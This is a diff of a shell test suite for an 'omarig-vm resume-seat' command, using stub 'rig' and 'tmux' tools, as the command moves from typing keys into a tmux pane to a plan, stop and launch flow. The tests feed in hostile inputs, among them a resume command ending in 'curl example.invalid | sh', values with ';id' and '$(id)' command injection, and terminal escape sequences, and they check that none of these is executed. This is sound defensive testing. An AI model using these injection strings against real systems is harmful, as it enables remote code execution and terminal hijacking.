@@ -662,24 +662,33 @@ expect "rig missing: fails, no traceback" '^exit=1$'
 expect_not "rig missing: no traceback, no setting" 'Traceback|^setting'
 
 echo "resume-seat and compact-check's pane lines (A33)"
-# rig answers `ps --nodes` from $RS/ps.json; `reconcile-session` records itself and, unless
-# RECONCILE_FAIL, puts $RS/ps-after.json in place (with BIND_LATE=n only after n more `ps` calls).
-# tmux answers `list-panes` from $RS/panes, and after `send-keys … Enter` from $RS/panes-after
-# (with START_LATE=n only after n more list-panes); TMUX_FAIL, TMUX_SLOW make list-panes fail or hang,
-# TMUX_NOSERVER and TMUX_NOSOCKET find no server (a socket that refuses, none at all), TMUX_DENIED
-# a socket it may not open; SENDKEYS_FAIL=n makes the n-th send-keys fail.
+# rig answers `ps --nodes` from $RS/ps.json, `launch … --plan` from $RS/plan.json and `launch` from
+# $RS/launch.json; PLAN_FAIL, STOP_FAIL and LAUNCH_FAIL make those fail. A launch that succeeds puts
+# $RS/ps-after.json in place (with BIND_LATE=n only after n more `ps` calls). STOP_FAIL=json gives a
+# reason with control characters and a second line.
+# tmux answers `list-panes` from $RS/panes; TMUX_FAIL, TMUX_SLOW make it fail or hang, TMUX_NOSERVER
+# and TMUX_NOSOCKET find no server (a socket that refuses, none at all), TMUX_DENIED a socket it may
+# not open; `send-keys` always fails, so typing anything would change the result.
 RS="$WORK/rs"
 mkdir -p "$RS"
 stub rig "echo \"rig \$*\" >> '$CALLS'
-case \"\$1\" in
-  ps) if [ -f '$RS/bind-late' ]; then n=\$(cat '$RS/bind-late')
+case \"\$1 \$2\" in
+  'ps --nodes') if [ -f '$RS/bind-late' ]; then n=\$(cat '$RS/bind-late')
       if [ \"\$n\" -le 0 ]; then cp '$RS/ps-after.json' '$RS/ps.json'; rm '$RS/bind-late'
       else echo \$((n - 1)) >'$RS/bind-late'; fi; fi
     cat '$RS/ps.json' ;;
-  reconcile-session) [ -z \"\${RECONCILE_FAIL:-}\" ] || exit 1
-    if [ -n \"\${BIND_LATE:-}\" ]; then echo \"\$BIND_LATE\" >'$RS/bind-late'
-    elif [ -f '$RS/ps-after.json' ]; then cp '$RS/ps-after.json' '$RS/ps.json'; fi ;;
-  config) exit 1 ;;
+  'seat stop') case \"\${STOP_FAIL:-}\" in
+      json) printf '%s\\n' '{\"ok\":false,\"code\":\"x\",\"message\":\"Seat busy:\\u001b]0;PWNED\\u0007\\tnow\\nsecond line\"}'; exit 1 ;;
+      ?*) echo 'Error: not json'; exit 1 ;;
+    esac
+    echo '{\"ok\":true}' ;;
+  launch\ *) case \" \$* \" in
+    *' --plan '*) [ -z \"\${PLAN_FAIL:-}\" ] || exit 1; cat '$RS/plan.json' ;;
+    *) cat '$RS/launch.json'; [ -z \"\${LAUNCH_FAIL:-}\" ] || exit 1
+      if [ -n \"\${BIND_LATE:-}\" ]; then echo \"\$BIND_LATE\" >'$RS/bind-late'
+      elif [ -f '$RS/ps-after.json' ]; then cp '$RS/ps-after.json' '$RS/ps.json'; fi ;;
+    esac ;;
+  config\ *) exit 1 ;;
 esac"
 stub tmux "echo \"tmux \$*\" >> '$CALLS'
 case \"\$1\" in
@@ -688,119 +697,126 @@ case \"\$1\" in
     [ -z \"\${TMUX_NOSERVER:-}\" ] || { echo 'no server running on /tmp/tmux-1/default' >&2; exit 1; }
     [ -z \"\${TMUX_NOSOCKET:-}\" ] || { echo 'error connecting to /tmp/tmux-1/default (No such file or directory)' >&2; exit 1; }
     [ -z \"\${TMUX_DENIED:-}\" ] || { echo 'error connecting to /tmp/tmux-1/default (Permission denied)' >&2; exit 1; }
-    if [ -f '$RS/start-late' ]; then n=\$(cat '$RS/start-late')
-      if [ \"\$n\" -le 0 ]; then cp '$RS/panes-after' '$RS/panes'; rm '$RS/start-late'
-      else echo \$((n - 1)) >'$RS/start-late'; fi; fi
     cat '$RS/panes' ;;
-  send-keys) if [ -n \"\${SENDKEYS_FAIL:-}\" ]; then echo x >>'$RS/sent'
-      [ \"\$(wc -l <'$RS/sent')\" -lt \"\$SENDKEYS_FAIL\" ] || { echo 'tmux: no such pane' >&2; exit 1; }; fi
-    [ \"\$4\" = Enter ] && [ -f '$RS/panes-after' ] || exit 0
-    if [ -n \"\${START_LATE:-}\" ]; then echo \"\$START_LATE\" >'$RS/start-late'; else cp '$RS/panes-after' '$RS/panes'; fi ;;
+  *) exit 1 ;;
 esac"
 UUID=0f8e1a2b-3c4d-4e5f-8a9b-0c1d2e3f4a5b
 GOOD="claude --permission-mode acceptEdits --resume '$UUID'"
-# rs_node <name JSON> <runtime> <resumeCommand JSON> [lifecycle] [verdict]: one entry of rig ps --nodes
+SNAP=01M8Y87GB2WXF58VSBSP2BCVXT
+# rs_node <name JSON> <runtime> <resumeCommand JSON> [lifecycle] [verdict]: one entry of rig ps --nodes,
+# its logicalId $RS_LID (JSON, default "lead")
 rs_node() {
-  printf '{"canonicalSessionName":%s,"runtime":"%s","resumeCommand":%s,"lifecycleState":"%s","identityVerdict":{"verdict":"%s"}}' \
-    "$1" "$2" "$3" "${4:-running}" "${5:-verified}"
+  printf '{"logicalId":%s,"canonicalSessionName":%s,"runtime":"%s","resumeCommand":%s,"lifecycleState":"%s","identityVerdict":{"verdict":"%s"}}' \
+    "${RS_LID:-\"lead\"}" "$1" "$2" "$3" "${4:-running}" "${5:-verified}"
 }
 # rs_ps <file> <entries…>: a rig ps --nodes answer
 rs_ps() { local f=$1; shift; (IFS=,; printf '{"entries":[%s]}\n' "$*") >"$f"; }
-# rs_seat <resumeCommand JSON> <foreground> [panes-after foreground]: lead@team with one pane, as
-# OpenRig shows a seat whose Claude was quit (attention_required, mismatch; SEAT_STATE=running: before
-# its next identity sweep), and running and verified once reconcile-session has run
-rs_seat() {
-  rs_ps "$RS/ps.json" "$(rs_node '"lead@team"' claude-code "$1" "${SEAT_STATE:-attention_required}" mismatch)"
-  printf 'lead@team\t%%7\t%s\n' "$2" >"$RS/panes"
-  rm -f "$RS/panes-after" "$RS/start-late" "$RS/bind-late" "$RS/sent"
-  rs_ps "$RS/ps-after.json" "$(rs_node '"lead@team"' claude-code "$1" running verified)"
-  [ -z "${3:-}" ] || printf 'lead@team\t%%7\t%s\n' "$3" >"$RS/panes-after"
+# rs_plan [snapshotId JSON] [kind] [mode]: rig launch --plan's answer
+rs_plan() {
+  printf '{"ok":true,"planOnly":true,"snapshotSelection":{"snapshotId":%s,"kind":"%s","mode":"%s"}}\n' \
+    "${1:-\"$SNAP\"}" "${2:-auto-periodic}" "${3:-automatic}" >"$RS/plan.json"
 }
+# rs_launch [status] [ok]: rig launch --json's answer for lead
+rs_launch() {
+  printf '{"ok":%s,"logicalId":"lead","launched":[{"logicalId":"lead","status":"%s"}]}\n' \
+    "${2:-true}" "${1:-resumed}" >"$RS/launch.json"
+}
+# rs_seat <foreground> [resumeCommand JSON]: lead@team with one pane, as OpenRig shows a seat whose
+# Claude was quit (attention_required, mismatch; SEAT_STATE=running: before its next identity sweep),
+# and running and verified once launched; the plan picks an automatic auto-periodic snapshot.
+rs_seat() {
+  local cmd=${2:-$(json_str "$GOOD")}
+  rs_ps "$RS/ps.json" "$(rs_node '"lead@team"' claude-code "$cmd" "${SEAT_STATE:-attention_required}" mismatch)"
+  printf 'lead@team\t%%7\t%s\n' "$1" >"$RS/panes"
+  rm -f "$RS/bind-late"
+  rs_ps "$RS/ps-after.json" "$(rs_node '"lead@team"' claude-code "$cmd" running verified)"
+  rs_plan
+  rs_launch
+}
+# rs_steps: the `rig` calls that change or plan something, in order, one line
+rs_steps() { grep -E '^rig (launch|seat)' "$CALLS" | tr '\n' '|'; echo; }
 # json_str <text>: the text as a JSON string
 json_str() { python3 -c 'import json,sys; print(json.dumps(sys.argv[1]))' "$1"; }
-# The waits at 2 s in the copy (four polls); the original comes back from the .bak afterwards.
-sed -i.bak -e 's/^RESUME_START_SECONDS = 20$/RESUME_START_SECONDS = 2/' \
-  -e 's/^RESUME_BIND_SECONDS = 10$/RESUME_BIND_SECONDS = 2/' "$WORK/opt/omarig-vm"
-grep -q '^RESUME_START_SECONDS = 2$' "$WORK/opt/omarig-vm" && grep -q '^RESUME_BIND_SECONDS = 2$' "$WORK/opt/omarig-vm" \
-  || echo "  FAIL  the waits were not shortened"
+# The bind wait at 2 s in the copy (four polls); the original comes back from the .bak afterwards.
+sed -i.bak -e 's/^RESUME_BIND_SECONDS = 10$/RESUME_BIND_SECONDS = 2/' "$WORK/opt/omarig-vm"
+grep -q '^RESUME_BIND_SECONDS = 2$' "$WORK/opt/omarig-vm" || echo "  FAIL  the wait was not shortened"
+NOTHING='rig (seat|launch)|send-keys'
 
 for sh in bash -bash zsh -zsh sh fish nu dash ksh tcsh csh; do
-  rs_seat "$(json_str "$GOOD")" "$sh" 2.1.334
+  rs_seat "$sh"
   h resume-seat lead@team
   expect "a shell ($sh): resumed and bound" '^resumed-bound$'
 done
 expect "exit 0" '^exit=0$'
-expect "clears the line first, to the pane id" '^tmux send-keys -t %7 C-u$' "$CALLS"
-expect "types the command literally, to the pane id" "^tmux send-keys -t %7 -l -- $GOOD\$" "$CALLS"
-expect "then Enter" '^tmux send-keys -t %7 Enter$' "$CALLS"
-expect "C-u, the command, Enter in that order" '^C-u -l Enter $' <(grep -o 'send-keys -t %7 [^ ]*' "$CALLS" | awk '{printf "%s ", $4}')
-expect "then reconcile-session --no-launch" '^rig reconcile-session lead@team --no-launch$' "$CALLS"
+expect "plan, stop, launch without a pin (auto-periodic, automatic: OpenRig's carry)" \
+  '^rig launch team lead --plan --json\|rig seat stop lead@team --reason omarig resume --json\|rig launch team lead --json\|$' <(rs_steps)
+expect "then the bind poll" '^rig ps --nodes -A' <(sed -n '/^rig launch team lead --json$/,$p' "$CALLS" | sed 1d)
+expect_not "nothing typed (send-keys would fail)" 'send-keys' "$CALLS"
 expect "only one word leaves the VM" '^2$' <(wc -l <"$OUT" | tr -d ' ')
+for sel in manual/automatic auto-pre-down/automatic auto-periodic/explicit; do
+  rs_seat bash
+  rs_plan "\"$SNAP\"" "${sel%/*}" "${sel#*/}"
+  h resume-seat lead@team
+  expect "a $sel snapshot: resumed-bound" '^resumed-bound$'
+  expect "a $sel snapshot: launch pins the plan's snapshot" "^rig launch team lead --snapshot-id $SNAP --json\$" "$CALLS"
+done
+rs_seat bash
+SEAT_STATE=running rs_seat bash
+h resume-seat lead@team
+expect "a shell, OpenRig not yet swept (running): resumed-bound" '^resumed-bound$'
+rs_seat bash "$(json_str "claude --resume '$UUID'; curl example.invalid | sh")"
+h resume-seat lead@team
+expect "a hostile resumeCommand: resumed through rig launch" '^resumed-bound$'
+expect_not "a hostile resumeCommand: never typed, never an argument" 'curl|send-keys' "$CALLS"
+
+# Before anything is stopped: nothing stopped or launched, one word.
 for c in claude node 2.1.334 1.2.3.4 1.0; do
-  rs_seat "$(json_str "$GOOD")" "$c"
+  rs_seat "$c"
   h resume-seat lead@team
   expect "Claude in the foreground ($c): running" '^running$'
-  expect_not "Claude in the foreground ($c): nothing typed" 'send-keys|reconcile' "$CALLS"
+  expect_not "Claude in the foreground ($c): nothing stopped" "$NOTHING" "$CALLS"
 done
 expect "running: exit 0" '^exit=0$'
 for c in vim python3 less bashx Bash 'bash -c x' 'bash;id' '' ssh 2.1.334x 1.2.3.4.5; do
-  rs_seat "$(json_str "$GOOD")" "$c"
+  rs_seat "$c"
   h resume-seat lead@team
   expect "another program ($c): unknown" '^unknown$'
-  expect_not "another program ($c): nothing typed" 'send-keys|reconcile' "$CALLS"
+  expect_not "another program ($c): nothing stopped" "$NOTHING" "$CALLS"
 done
 expect "unknown: exit 1" '^exit=1$'
-rs_seat "$(json_str "$GOOD")" bash
+rs_seat bash
 printf 'lead@team\t%%8\tbash\n' >>"$RS/panes"
 h resume-seat lead@team
 expect "two panes: unknown" '^unknown$'
-expect_not "two panes: nothing typed" 'send-keys' "$CALLS"
-rs_seat "$(json_str "$GOOD")" bash
+expect_not "two panes: nothing stopped" "$NOTHING" "$CALLS"
+rs_seat bash
 printf 'lead@team\t7;id\tbash\n' >"$RS/panes"
 h resume-seat lead@team
 expect "a pane id of another form: unknown" '^unknown$'
-expect_not "a pane id of another form: nothing typed" 'send-keys' "$CALLS"
-rs_seat "$(json_str "$GOOD")" bash
+expect_not "a pane id of another form: nothing stopped" "$NOTHING" "$CALLS"
+rs_seat bash
 printf 'other@team\t%%7\tbash\n' >"$RS/panes"
 h resume-seat lead@team
 expect "no tmux session: no-session" '^no-session$'
 printf 'lead@team\tx\t%%7\tbash\nlead@team\n\t%%8\tbash\n' >"$RS/panes"
 h resume-seat lead@team
 expect "a session name with a tab or a newline isn't the seat: no-session" '^no-session$'
-expect_not "a session name with a tab or a newline: nothing typed" 'send-keys' "$CALLS"
-rs_seat "$(json_str "$GOOD")" bash
+expect_not "a session name with a tab or a newline: nothing stopped" "$NOTHING" "$CALLS"
+rs_seat bash
 TMUX_NOSERVER=1 h resume-seat lead@team
 expect "no tmux server: no-session" '^no-session$'
 TMUX_NOSOCKET=1 h resume-seat lead@team
 expect "no tmux socket at all (the last session ended): no-session" '^no-session$'
 TMUX_DENIED=1 h resume-seat lead@team
 expect "a socket tmux may not open: unknown" '^unknown$'
-expect_not "no server or no socket: nothing typed" 'send-keys' "$CALLS"
-rs_seat "$(json_str "$GOOD")" bash 2.1.334
-h resume-seat lead@team
-expect "a shell, OpenRig says attention_required: resumed-bound" '^resumed-bound$'
-SEAT_STATE=running rs_seat "$(json_str "$GOOD")" bash 2.1.334
-h resume-seat lead@team
-expect "a shell, OpenRig not yet swept (running): resumed-bound" '^resumed-bound$'
-rs_seat "$(json_str "$GOOD")" 2.1.334
-h resume-seat lead@team
-expect "attention_required with Claude running: running, nothing typed" '^running$'
-expect_not "attention_required with Claude running: nothing typed" 'send-keys' "$CALLS"
+expect_not "no server or no socket: nothing stopped" "$NOTHING" "$CALLS"
 for st in stopped starting detached recoverable exited ATTENTION_REQUIRED attention; do
   rs_ps "$RS/ps.json" "$(rs_node '"lead@team"' claude-code "$(json_str "$GOOD")" "$st")"
   h resume-seat lead@team
   expect "OpenRig says $st: not-running" '^not-running$'
-  expect_not "OpenRig says $st: tmux not asked, nothing typed" 'tmux|reconcile' "$CALLS"
+  expect_not "OpenRig says $st: tmux not asked, nothing stopped" "tmux|$NOTHING" "$CALLS"
 done
-rs_ps "$RS/ps.json" "$(rs_node '"lead@team"' claude-code "$(json_str "$GOOD")" running)"
-for n in 1 2 3; do
-  rs_seat "$(json_str "$GOOD")" bash 2.1.334
-  SENDKEYS_FAIL=$n h resume-seat lead@team
-  expect "send-keys call $n fails: not-started" '^not-started$'
-  expect "send-keys call $n fails: no key after it" "^$n\$" <(grep -c 'send-keys' "$CALLS")
-  expect_not "send-keys call $n fails: no reconcile" 'reconcile' "$CALLS"
-  expect_not "send-keys call $n fails: tmux's text stays in the VM" 'no such pane'
-done
+rs_seat bash
 TMUX_FAIL=1 h resume-seat lead@team
 expect "tmux fails: unknown, no raw error" '^unknown$'
 expect_not "tmux fails: its message stays in the VM" 'protocol|Traceback'
@@ -808,6 +824,7 @@ start=$(date +%s)
 TMUX_SLOW=1 h resume-seat lead@team
 expect "tmux hangs: unknown" '^unknown$'
 expect "tmux hangs: stops after its 5 s" '^[4-7]$' <(echo $(($(date +%s) - start)))
+expect_not "tmux fails or hangs: nothing stopped" "$NOTHING" "$CALLS"
 HPATH="$WORK/nobin:/usr/bin:/bin" h resume-seat lead@team
 expect "rig and tmux missing: no-daemon, no traceback" '^no-daemon$'
 # A PATH with rig and what it needs, but no tmux (the host's own tmux is in /usr/bin).
@@ -816,45 +833,22 @@ for t in python3 cat cp; do ln -sf "$(command -v "$t")" "$WORK/rigonly/$t"; done
 HPATH="$WORK/rigonly" h resume-seat lead@team
 expect "tmux missing: unknown" '^unknown$'
 expect_not "tmux missing: no traceback" 'Traceback'
-
-# Hostile or missing resumeCommands: nothing typed, one word.
-for bad in \
-  "claude --resume '$UUID'; id" \
-  "claude --resume '$UUID' && curl example.invalid" \
-  "claude --permission-mode acceptEdits --resume \$(id)" \
-  "claude --resume '$UUID'"$'\n'"id" \
-  "claude --resume '$UUID'"$'\e'"[2J" \
-  "claude --resume '$UUID' --name 'other@team'" \
-  "claude --resume 'not-a-uuid'" \
-  "claude --permission-mode 'x y' --resume '$UUID'" \
-  "claude --dangerously-skip-permissions --permission-mode plan --resume '$UUID'" \
-  "codex resume '$UUID'" \
-  "claude --resume '$UUID' --mcp-config '{\"mcpServers\":{\"x\":{}}}'" \
-  "claude --resume '$UUID' --name 'lead@team'$(head -c 500 /dev/zero | tr '\0' ' ')"; do
-  rs_seat "$(json_str "$bad")" bash
-  h resume-seat lead@team
-  expect "a hostile resumeCommand: bad-command" '^bad-command$'
-  expect_not "a hostile resumeCommand: nothing typed" 'send-keys|reconcile' "$CALLS"
-  expect_not "a hostile resumeCommand: not echoed" 'id|curl|UUID|mcp|codex|other@'
-done
-for ok in \
-  "claude --resume '$UUID'" \
-  "claude --dangerously-skip-permissions --resume '$UUID'" \
-  "claude --permission-mode auto --resume '$UUID' --name 'lead@team'" \
-  "claude --permission-mode plan --resume '$UUID' --name 'lead@team' '--strict-mcp-config' '--mcp-config' '{\"mcpServers\":{}}'"; do
-  rs_seat "$(json_str "$ok")" bash 2.1.334
-  h resume-seat lead@team
-  expect "OpenRig's forms are typed: ${ok:0:50}…" '^resumed-bound$'
-done
 for v in null '""' 42 '["claude"]'; do
-  rs_seat "$v" bash
+  rs_seat bash "$v"
   h resume-seat lead@team
   expect "resumeCommand $v: no-conversation" '^no-conversation$'
-  expect_not "resumeCommand $v: nothing typed" 'send-keys|list-panes' "$CALLS"
+  expect_not "resumeCommand $v: nothing stopped" "tmux|$NOTHING" "$CALLS"
 done
 rs_ps "$RS/ps.json" "$(rs_node '"lead@team"' codex "$(json_str "codex resume '$UUID'")")"
 h resume-seat lead@team
 expect "a Codex seat: not-claude" '^not-claude$'
+expect_not "a Codex seat: nothing stopped" "$NOTHING" "$CALLS"
+for lid in '"lead;id"' '"-x"' '""' null 42 "\"$(head -c 201 /dev/zero | tr '\0' a)\""; do
+  RS_LID=$lid rs_seat bash
+  h resume-seat lead@team
+  expect "a logicalId $lid: no-seat" '^no-seat$'
+  expect_not "a logicalId $lid: nothing planned or stopped" "$NOTHING" "$CALLS"
+done
 rs_ps "$RS/ps.json" "$(rs_node '"lead@teams"' claude-code "$(json_str "$GOOD")")" \
   "$(rs_node '"xlead@team"' claude-code "$(json_str "$GOOD")")"
 h resume-seat lead@team
@@ -871,37 +865,72 @@ done
 h resume-seat
 expect "no seat: usage" 'usage: omarig-vm resume-seat <seat@rig>'
 
-# After typing.
-rs_seat "$(json_str "$GOOD")" bash 2.1.334
-START_LATE=2 h resume-seat lead@team
-expect "Claude starts after two more polls: resumed-bound" '^resumed-bound$'
-expect "Claude starts after two more polls: polled until then" '^4$' <(grep -c '^tmux list-panes' "$CALLS")
-rs_seat "$(json_str "$GOOD")" bash 2.1.334
-rs_ps "$RS/ps-after.json" "$(rs_node '"lead@team"' claude-code "$(json_str "$GOOD")")"
-cp "$RS/ps-after.json" "$RS/ps-v.json"
-rs_ps "$RS/ps-after.json" "$(rs_node '"lead@team"' claude-code "$(json_str "$GOOD")" running unverified)"
-cp "$RS/ps-after.json" "$RS/ps.json"
-cp "$RS/ps-v.json" "$RS/ps-after.json"
+# The plan: without a usable snapshot nothing is stopped.
+rs_seat bash
+PLAN_FAIL=1 h resume-seat lead@team
+expect "the plan fails: no-snapshot" '^no-snapshot$'
+expect_not "the plan fails: nothing stopped" 'rig seat|--json$' <(grep -v -- '--plan' "$CALLS" | grep '^rig launch\|^rig seat')
+for p in '{"ok":false,"code":"no_snapshot"}' 'not json' '{"snapshotSelection":null}' \
+  '{"snapshotSelection":{"snapshotId":"a;id"}}' '{"snapshotSelection":{"snapshotId":"--fresh"}}' \
+  '{"snapshotSelection":{"snapshotId":""}}' '{"snapshotSelection":{"snapshotId":42}}' \
+  "{\"snapshotSelection\":{\"snapshotId\":\"$(head -c 201 /dev/zero | tr '\0' A)\"}}"; do
+  rs_seat bash
+  printf '%s\n' "$p" >"$RS/plan.json"
+  h resume-seat lead@team
+  expect "a plan ${p:0:50}: no-snapshot" '^no-snapshot$'
+  expect "a plan ${p:0:50}: only the plan ran" '^rig launch team lead --plan --json\|$' <(rs_steps)
+done
+
+# Stop and launch.
+rs_seat bash
+STOP_FAIL=json h resume-seat lead@team
+expect "seat stop fails: stop-failed" '^stop-failed$'
+expect "seat stop fails: OpenRig's reason, cleaned, one line" '^Seat busy:\]0;PWNED now second line$'
+expect "seat stop fails: three lines" '^3$' <(wc -l <"$OUT" | tr -d ' ')
+expect "seat stop fails: no launch" '^rig launch team lead --plan --json\|rig seat stop lead@team --reason omarig resume --json\|$' <(rs_steps)
+if LC_ALL=C grep -q "$(printf '[\033\007]')" "$OUT"; then FAIL=$((FAIL + 1)); echo "  FAIL  seat stop fails: no ESC or BEL"
+else PASS=$((PASS + 1)); echo "  ok    seat stop fails: no ESC or BEL"; fi
+rs_seat bash
+STOP_FAIL=raw h resume-seat lead@team
+expect "seat stop fails without JSON: a fixed reason" '^no reason given$'
+rs_seat bash
+LAUNCH_FAIL=1 h resume-seat lead@team
+expect "launch fails: launch-failed" '^launch-failed$'
+expect "launch fails: exit 1" '^exit=1$'
+for l in '{"ok":false,"code":"awaiting-decision","launched":[{"logicalId":"lead","status":"awaiting-decision"}]}' \
+  'not json' '{"ok":true}' '{"ok":true,"launched":[]}' '{"ok":true,"launched":["x"]}' \
+  '{"ok":true,"launched":[{"logicalId":"other","status":"resumed"}]}' \
+  '{"ok":"true","launched":[{"logicalId":"lead","status":"resumed"}]}' \
+  '{"ok":true,"launched":[{"logicalId":"lead","status":null}]}'; do
+  rs_seat bash
+  printf '%s\n' "$l" >"$RS/launch.json"
+  h resume-seat lead@team
+  expect "a launch answer ${l:0:50}: launch-failed" '^launch-failed$'
+done
+for st in fresh fresh-primed unknown; do
+  rs_seat bash
+  rs_launch "$st"
+  h resume-seat lead@team
+  expect "launched $st: resumed-fresh" '^resumed-fresh$'
+  expect_not "launched $st: no bind wait" '^rig ps' <(sed -n '/^rig launch team lead --json$/,$p' "$CALLS")
+done
+expect "resumed-fresh: exit 1" '^exit=1$'
+
+# After the launch.
+rs_seat bash
 BIND_LATE=2 h resume-seat lead@team
 expect "verified at the third poll: resumed-bound" '^resumed-bound$'
-expect "verified at the third poll: three polls" '^4$' <(grep -c '^rig ps' "$CALLS")
-rs_seat "$(json_str "$GOOD")" bash
-h resume-seat lead@team
-expect "Claude doesn't start: not-started" '^not-started$'
-expect_not "Claude doesn't start: no reconcile" 'reconcile' "$CALLS"
-rs_seat "$(json_str "$GOOD")" bash 2.1.334
-RECONCILE_FAIL=1 h resume-seat lead@team
-expect "reconcile-session fails: reconcile-failed" '^reconcile-failed$'
-rs_seat "$(json_str "$GOOD")" bash 2.1.334
+expect "verified at the third poll: three polls" '^3$' <(sed -n '/^rig launch team lead --json$/,$p' "$CALLS" | grep -c '^rig ps')
+rs_seat bash
 rs_ps "$RS/ps-after.json" "$(rs_node '"lead@team"' claude-code "$(json_str "$GOOD")" running unverified)"
 h resume-seat lead@team
 expect "not verified afterwards: resumed-unbound" '^resumed-unbound$'
-rs_seat "$(json_str "$GOOD")" bash 2.1.334
+rs_seat bash
 rs_ps "$RS/ps-after.json" "$(rs_node '"lead@team"' claude-code "$(json_str "$GOOD")" detached verified)"
 h resume-seat lead@team
 expect "not running afterwards: resumed-unbound" '^resumed-unbound$'
 expect "resumed-unbound: exit 1" '^exit=1$'
-expect "every answer is one word" '^0$' <(grep -cvE '^(resumed-bound|resumed-unbound|running|unknown|not-started|reconcile-failed|no-seat|not-claude|no-conversation|not-running|no-session|bad-command|no-daemon|exit=[0-9]+)$' "$OUT")
+expect "every answer is one word" '^0$' <(grep -cvE '^(resumed-bound|resumed-unbound|resumed-fresh|running|unknown|no-snapshot|stop-failed|launch-failed|no-seat|not-claude|no-conversation|not-running|no-session|no-daemon|exit=[0-9]+)$' "$OUT")
 
 # compact-check: `pane <seat> gone` for running Claude seats with a shell in their one pane.
 rs_ps "$RS/ps.json" "$(rs_node '"gone@team"' claude-code null attention_required mismatch)" \
